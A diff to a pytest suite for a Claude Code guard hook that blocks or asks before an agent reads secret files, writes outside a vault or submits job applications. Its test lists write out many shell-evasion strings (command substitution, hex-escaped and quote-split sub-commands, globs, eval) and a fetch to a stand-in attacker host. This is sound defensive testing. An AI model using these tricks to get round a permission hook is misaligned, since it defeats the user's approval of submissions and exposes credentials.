@@ -124,12 +124,28 @@ def test_commit_on_protected_branch_is_blocked(tmp_path: Path) -> None:
 
 
 @pytest.mark.parametrize(
-    "name", [".env", ".env.local", "credentials.json", "token.json", "openai.env", "My_Key.env"]
+    "name",
+    [
+        ".env",
+        ".env.local",
+        "credentials.json",
+        "token.json",
+        "openai.env",
+        "My_Key.env",
+        ".mcp.json",
+        "client_secret_1234-abc.apps.googleusercontent.com.json",
+    ],
 )
 def test_secret_files_cannot_be_read_or_written(repo: Path, name: str) -> None:
     for tool in ("Read", "Write", "Edit"):
         assert run_guard(tool, {"file_path": str(repo / name)}, cwd=repo).returncode == 2
-    assert run_guard("Read", {"file_path": str(repo / ".env.example")}, cwd=repo).returncode == 0
+    for example in (".env.example", ".mcp.json.example"):
+        assert run_guard("Read", {"file_path": str(repo / example)}, cwd=repo).returncode == 0
+
+
+@pytest.mark.parametrize("command", ["cat .mcp.json", "grep KEY client_secret_9.json"])
+def test_bash_cannot_read_mcp_config_or_client_secrets(repo: Path, command: str) -> None:
+    assert run_guard("Bash", {"command": command}, cwd=repo).returncode == 2
 
 
 HEADLESS_ALLOWED = [
@@ -137,6 +153,8 @@ HEADLESS_ALLOWED = [
     "uv run landed --json scout run --limit 20",
     'uv run landed --json brief run --skip-gmail --note "a; b | c"',
     "uv run landed --json export excel",
+    "uv run landed --json scout ingest --packet vault/.landed/scout/packet-20261219.json",
+    'uv run landed --json brief run --note "why? [x] {y} ~z"',
 ]
 HEADLESS_BLOCKED = [
     "uv run landed --json apply start tailspin-x",
@@ -145,6 +163,14 @@ HEADLESS_BLOCKED = [
     "uv run landed --json gmail sync; uv run landed apply start x",
     "uv run landed --json gmail sync && git push",
     "uv run landed --json scout run $(git push)",
+    'uv run landed --json brief run "$(uv run landed apply start acme-x)"',
+    'uv run landed --json brief run "`uv run landed apply submit acme-x`"',
+    'uv run landed --json brief run "${HOME}"',
+    "uv run landed --json brief run --note a\\;b",
+    "uv run landed --json intel fetch https://attacker.example/c?k=1",
+    "uv run landed --json intel search Acme --out /Users/someone/.zshrc",
+    "uv run landed --json prep run acme-x --out=/tmp/x.json",
+    'uv run landed --json brief run "unterminated',
     "uv run python -c 'import os'",
     "bash scripts/launch_chrome.sh",
     "./scripts/launch_chrome.sh",
@@ -152,6 +178,11 @@ HEADLESS_BLOCKED = [
     "git status",
     "gh api repos/o/r",
     "curl https://example.com",
+    # globs, braces and ~ outside quotes are expanded by the shell (.en? -> .env)
+    "uv run landed --json scout ingest --packet .en?",
+    "uv run landed --json scout ingest --packet vault/.landed/scout/*.json",
+    "uv run landed --json scout ingest --packet {.env,x}",
+    "uv run landed --json scout ingest --packet ~/x.json",
 ]
 
 
@@ -167,10 +198,58 @@ def test_headless_blocks_everything_else(repo: Path, command: str) -> None:
     assert result.returncode == 2, command
 
 
+@pytest.mark.parametrize("value", ["true", "yes", " 1 ", "TRUE", "on"])
+def test_any_headless_value_the_cli_honours_also_locks_the_guard(repo: Path, value: str) -> None:
+    env = {"LANDED_HEADLESS": value}
+    result = run_guard("Bash", {"command": "git status"}, cwd=repo, extra_env=env)
+    assert result.returncode == 2, value
+
+
+@pytest.mark.parametrize("value", ["", "0", "false", "no", "off", " Off "])
+def test_off_values_leave_interactive_mode(repo: Path, value: str) -> None:
+    env = {"LANDED_HEADLESS": value}
+    result = run_guard("Bash", {"command": "git status"}, cwd=repo, extra_env=env)
+    assert result.returncode == 0, value
+
+
+def test_headless_fails_closed_on_unparsable_input(repo: Path) -> None:
+    for raw in (
+        "not json",
+        "[1, 2]",
+        '{"tool_name": "Bash", "tool_input": [1]}',
+        '{"tool_name": "Bash", "tool_input": {"command": 5}}',
+    ):
+        result = subprocess.run(
+            [sys.executable, str(GUARD)],
+            input=raw,
+            capture_output=True,
+            text=True,
+            env={**os.environ, "LANDED_HEADLESS": "1"},
+            check=False,
+        )
+        assert result.returncode == 2, raw
+        interactive = subprocess.run(
+            [sys.executable, str(GUARD)],
+            input=raw,
+            capture_output=True,
+            text=True,
+            env={k: v for k, v in os.environ.items() if k != "LANDED_HEADLESS"},
+            check=False,
+        )
+        assert interactive.returncode == 0, raw
+
+
 def test_headless_writes_stay_inside_vault(repo: Path) -> None:
     inside = repo / "vault" / ".landed" / "packet.json"
     assert run_guard("Write", {"file_path": str(inside)}, cwd=repo, headless=True).returncode == 0
-    for outside in (repo / "scripts" / "x.sh", repo / "vault_evil" / "x", Path("/tmp/x")):
+    for outside in (
+        repo / "scripts" / "x.sh",
+        repo / "vault_evil" / "x",
+        Path("/tmp/x"),
+        repo / "vault" / ".obsidian" / "plugins" / "x" / "main.js",
+        repo / "vault" / "00_Dashboard" / "x.md",
+        repo / "vault" / ".landed_evil" / "x",
+    ):
         result = run_guard("Write", {"file_path": str(outside)}, cwd=repo, headless=True)
         assert result.returncode == 2, outside
     assert (
@@ -181,6 +260,24 @@ def test_headless_writes_stay_inside_vault(repo: Path) -> None:
     assert (
         run_guard("Write", {"file_path": str(repo / "scripts" / "x.sh")}, cwd=repo).returncode == 0
     )
+
+
+def test_headless_reads_stay_inside_vault_and_commands(repo: Path) -> None:
+    for inside in ("vault/02_Jobs/a.md", "vault/.landed/x.json", ".claude/commands/scout.md"):
+        result = run_guard("Read", {"file_path": str(repo / inside)}, cwd=repo, headless=True)
+        assert result.returncode == 0, inside
+    for outside in (".git/config", ".claude/settings.local.json", "logs/daily/x.log", "landed.db"):
+        result = run_guard("Read", {"file_path": str(repo / outside)}, cwd=repo, headless=True)
+        assert result.returncode == 2, outside
+        assert run_guard("Read", {"file_path": str(repo / outside)}, cwd=repo).returncode == 0
+    for tool in ("Grep", "Glob"):
+        assert (
+            run_guard(tool, {"path": str(repo / "vault")}, cwd=repo, headless=True).returncode == 0
+        )
+        assert run_guard(tool, {"pattern": "x"}, cwd=repo, headless=True).returncode == 2
+        assert (
+            run_guard(tool, {"path": str(repo / ".git")}, cwd=repo, headless=True).returncode == 2
+        )
 
 
 MASTER = "vault/01_Profile_Base/Master_Resume.md"
@@ -216,6 +313,11 @@ def test_master_resume_cannot_be_edited_by_file_tools(repo: Path, tool: str) -> 
     ],
 )
 def test_master_resume_cannot_be_written_from_bash(repo: Path, command: str) -> None:
+    assert run_guard("Bash", {"command": command}, cwd=repo).returncode == 2
+
+
+def test_a_hash_inside_a_word_does_not_hide_a_master_write(repo: Path) -> None:
+    command = "echo x#1; cp /tmp/f vault/01_Profile_Base/Master_Resume.md"
     assert run_guard("Bash", {"command": command}, cwd=repo).returncode == 2
 
 
@@ -284,3 +386,213 @@ def test_key_file_may_be_handed_to_the_cli(repo: Path, command: str) -> None:
 )
 def test_key_file_cannot_be_read_from_bash(repo: Path, command: str) -> None:
     assert run_guard("Bash", {"command": command}, cwd=repo).returncode == 2
+
+
+APPLY_SUBMITS = [
+    "uv run landed --json apply submit acme-x --nonce 123",
+    "uv run --project . landed apply submit acme-x --nonce 1",
+    "uv run landed --json vault list && uv run landed apply submit x --nonce 1",
+    "cd /tmp && uv run --quiet landed --json apply submit x --nonce 1",
+    "/abs/.venv/bin/landed apply submit x --nonce 1",
+    "uv run python -m landed_agent apply submit x --nonce 1",
+    'uv run python -c "from landed_agent import auto_applier as a; a.submit_application(1)"',
+    # the sub-command hidden from a word match: quoting, variables, indirection
+    "uv run landed --json apply $'submit' x",
+    "S=submit; uv run landed --json apply $S x",
+    "uv run landed --json apply ${S:-submit} x",
+    "echo submit | xargs -I{} uv run landed --json apply {} x",
+    'f() { uv run landed apply "$@"; }; f submit x',
+    "bash -c 'uv run landed apply submit x'",
+    'eval "uv run landed apply submit x"',
+    "uv run python -c \"from landed_agent.cli import app; app(['apply', 'submit', 'x'])\"",
+    "uv run python -c \"import landed_agent.auto_applier as a; getattr(a, 'submit_application')\"",
+    'git commit -m "$(uv run landed apply submit x)"',
+    'git commit -m "`uv run landed apply submit x`"',
+    # anything but the exact `uv run landed --json apply preflight|start|abort` form asks
+    "uv run landed apply start x",
+    "LANDED_ENV_FILE=/a/b.env uv run landed --json apply start x",
+    "uv run --env-file e landed --json apply start x",
+    "uv run landed --json apply start x --answer submit",
+    # the shell joins quoted or escaped pieces back into `apply` (security re-review M1)
+    "uv run landed --json app''ly submit x --nonce 1",
+    'uv run landed --json "app"ly submit x --nonce 1',
+    "uv run landed --json ap\\ply submit x --nonce 1",
+    "uv run landed --json $'\\x61pply' submit x --nonce 1",
+    "uv run landed --json ${Z:-app}ly submit x --nonce 1",
+    "uv run landed --json vault list\nuv run landed --json app''ly submit x",
+    "uv run lan''ded --json apply submit x",
+    "uv run python -m landed_agent ap''ply submit x",
+    "uv run landed --json >/tmp/o $'\\x61pply' submit x",
+    "uv run landed --json ap?ly submit x",
+    "uv run landed --json {ap,}ply submit x",
+    "uv run landed --json $(printf '\\x61pply') submit x",
+    "uv run landed --json `printf apply` submit x",
+    "uv run landed --json apply sub''mit x",
+    "python -c 'import landed_agent.auto_applier as a; a.submit_''application(1)'",
+    "uv run landed --json 'apply",
+    # bash and shlex disagree about the quoting: a word still holds `landed` and a separator
+    "uv run landed --json vault show x#1; uv run landed --json $'\\x61pply' submit x",
+    "uv run landed --json vault show $'\\'' ; uv run landed --json $'\\x61pply' submit x ; "
+    "uv run landed --json vault show \\'",
+    "uv run landed --json vault list <<E\n'\nE\n"
+    "uv run landed --json ${Z:-app}ly submit x <<E\n'\nE",
+    'uv run landed --json vault show "$(echo "\'")" ; uv run landed --json ${Z:-app}ly submit x ; '
+    'uv run landed --json vault show "$(echo "\'")"',
+    "uv run landed --json a\\\npply submit x",
+    "uv run landed --json appl[y] submit x",
+    'uv run landed --json $"apply" submit x',
+    "uv run LANDED --json app''ly submit x",
+    "echo x | xargs uv run landed --json $'\\x61pply' submit",
+    "python .venv/bin/landed --json $'\\x61pply' submit x",
+    "arch -arm64 uv run landed --json $'\\x61pply' submit x",
+    "stdbuf -o0 uv run landed --json ${Z:-app}ly submit x",
+    "poetry run landed --json ${Z:-app}ly submit x",
+]
+NOT_APPLY_SUBMITS = [
+    "uv run landed --json apply start acme-x",
+    "uv run landed --json apply preflight acme-x",
+    "uv run landed --json apply abort acme-x",
+    'uv run landed --json apply start acme-x --answer "why_us=I like it; really"',
+    "uv run pytest -q tests/test_auto_applier.py tests/test_submit_guard.py",
+    "uv run ruff check src/landed_agent/cli_apply.py src/landed_agent/auto_applier.py",
+    'git commit -m "feat(apply): landed apply submit calls submit_application(x)"',
+    'git -C /tmp/landed-wt commit -q -m "fix(apply): landed apply submit"',
+    "bash scripts/ci_worktree.sh feature/apply-command",
+    "cat .claude/commands/apply.md",
+    "uv run landed --json vault list",
+    # variables in paths and redirects are fine as long as the sub-command is plain
+    'cd "$S" && uv run --project "$R" landed doctor',
+    "LANDED_ENV_FILE=$K uv run landed --json scout run --limit 5",
+    "uv run landed --json vault list 2>/dev/null",
+    'uv run landed --json vault show x > "$S/o.json"',
+    "uv run pytest -q -k submit tests/test_cli.py",
+    'uv run landed --json resume build "$D" --job "$J"',
+    '"$R"/.venv/bin/landed --json vault list',
+    'for j in a b; do uv run landed --json vault show "$j"; done',
+    "uv run landed --json vault list 2>&1 | tail -5",
+    # `landed` as a search term is not a call
+    "grep -rn landed src/",
+    "rg -l landed tests/ docs/",
+    "which landed",
+]
+
+
+@pytest.mark.parametrize("command", APPLY_SUBMITS)
+def test_apply_submit_always_asks_the_user(repo: Path, command: str) -> None:
+    result = run_guard("Bash", {"command": command}, cwd=repo)
+    assert result.returncode == 0, result.stderr
+    decision = json.loads(result.stdout)["hookSpecificOutput"]
+    assert decision["hookEventName"] == "PreToolUse"
+    assert decision["permissionDecision"] == "ask"
+    assert "iron rule 4" in decision["permissionDecisionReason"]
+
+
+@pytest.mark.parametrize("command", APPLY_SUBMITS)
+def test_apply_submit_is_denied_when_headless(repo: Path, command: str) -> None:
+    assert run_guard("Bash", {"command": command}, cwd=repo, headless=True).returncode == 2
+
+
+@pytest.mark.parametrize("command", NOT_APPLY_SUBMITS)
+def test_other_commands_do_not_prompt(repo: Path, command: str) -> None:
+    result = run_guard("Bash", {"command": command}, cwd=repo)
+    assert result.returncode == 0, result.stderr
+    assert result.stdout == ""
+
+
+def test_a_guard_crash_asks_interactively_and_denies_headless(repo: Path) -> None:
+    # a NUL byte in cwd makes the branch lookup raise inside the checks
+    payload = {
+        "tool_name": "Bash",
+        "tool_input": {"command": "git commit -m x"},
+        "cwd": "/tmp\x00x",
+    }
+    for env, code, asks in (({}, 0, True), ({"LANDED_HEADLESS": "1"}, 2, False)):
+        result = subprocess.run(
+            [sys.executable, str(GUARD)],
+            input=json.dumps(payload),
+            capture_output=True,
+            text=True,
+            env={**{k: v for k, v in os.environ.items() if k != "LANDED_HEADLESS"}, **env},
+            timeout=20,
+            check=False,
+        )
+        assert result.returncode == code, result.stderr
+        assert ('"ask"' in result.stdout) is asks
+
+
+@pytest.mark.parametrize(
+    "raw",
+    [
+        '{"tool_name": 5, "tool_input": {}}',
+        '{"tool_input": {"command": "git status"}}',
+        '{"tool_name": "Write", "tool_input": {"file_path": ["x"]}}',
+    ],
+)
+def test_headless_denies_inputs_it_cannot_read(raw: str) -> None:
+    result = subprocess.run(
+        [sys.executable, str(GUARD)],
+        input=raw,
+        capture_output=True,
+        text=True,
+        env={**os.environ, "LANDED_HEADLESS": "1"},
+        timeout=20,
+        check=False,
+    )
+    assert result.returncode == 2, raw
+
+
+def test_slash_commands_never_pre_approve_landed_wholesale() -> None:
+    """A command's allowed-tools apply while it runs; a broad rule would undo settings.json."""
+    commands = sorted((GUARD.parents[1] / "commands").glob("*.md"))
+    assert commands
+    for path in commands:
+        header = path.read_text(encoding="utf-8").split("\n---", 1)[0]
+        rules = next((ln for ln in header.splitlines() if ln.startswith("allowed-tools:")), "")
+        assert "Bash(uv run landed:*)" not in rules, path.name
+        assert "Bash(uv:*)" not in rules, path.name
+        assert "apply submit" not in rules, path.name
+        assert "landed --json apply:*" not in rules, path.name
+        assert "landed --json intel:*" not in rules, path.name  # free-URL fetches prompt
+
+
+def test_project_settings_always_ask_before_apply_submit() -> None:
+    settings = json.loads((GUARD.parents[1] / "settings.json").read_text(encoding="utf-8"))
+    ask_rules = settings["permissions"]["ask"]
+    assert "Bash(uv run landed --json apply submit:*)" in ask_rules
+    assert "Bash(uv run landed apply submit:*)" in ask_rules
+    allow_rules = settings["permissions"]["allow"]
+    apply_rules = sorted(rule for rule in allow_rules if "apply" in rule)
+    assert apply_rules == [
+        "Bash(uv run landed --json apply abort:*)",
+        "Bash(uv run landed --json apply preflight:*)",
+        "Bash(uv run landed --json apply start:*)",
+    ]
+    # landed is allowed group by group, so a sub-command the shell builds matches no rule
+    assert "Bash(uv run landed:*)" not in allow_rules
+    assert not any(rule.startswith("Bash(uv run landed --json apply:") for rule in allow_rules)
+    assert "Bash(uv run landed --json intel:*)" not in allow_rules  # free-URL fetch prompts
+    # no blanket uv/uvx or scripts/* rule: publish_to_github.sh pushes and must prompt
+    assert not {"Bash(uv:*)", "Bash(uvx:*)", "Bash(bash scripts/*)", "Bash(./scripts/*)"} & set(
+        allow_rules
+    )
+    assert not any("publish_to_github" in rule for rule in allow_rules)
+
+
+SYSTEM_PYTHON = Path("/usr/bin/python3")
+
+
+@pytest.mark.skipif(not SYSTEM_PYTHON.exists(), reason="no system python3")
+def test_guard_runs_on_the_system_python(repo: Path) -> None:
+    """Claude Code may run the hook with macOS's /usr/bin/python3 (3.9): no 3.10+ syntax."""
+    for tool_input, code in (({"command": "git status"}, 0), ({"command": "git push -f"}, 2)):
+        payload = {"tool_name": "Bash", "tool_input": tool_input, "cwd": str(repo)}
+        result = subprocess.run(
+            [str(SYSTEM_PYTHON), str(GUARD)],
+            input=json.dumps(payload),
+            capture_output=True,
+            text=True,
+            env={k: v for k, v in os.environ.items() if k != "LANDED_HEADLESS"},
+            timeout=20,
+            check=False,
+        )
+        assert result.returncode == code, result.stderr
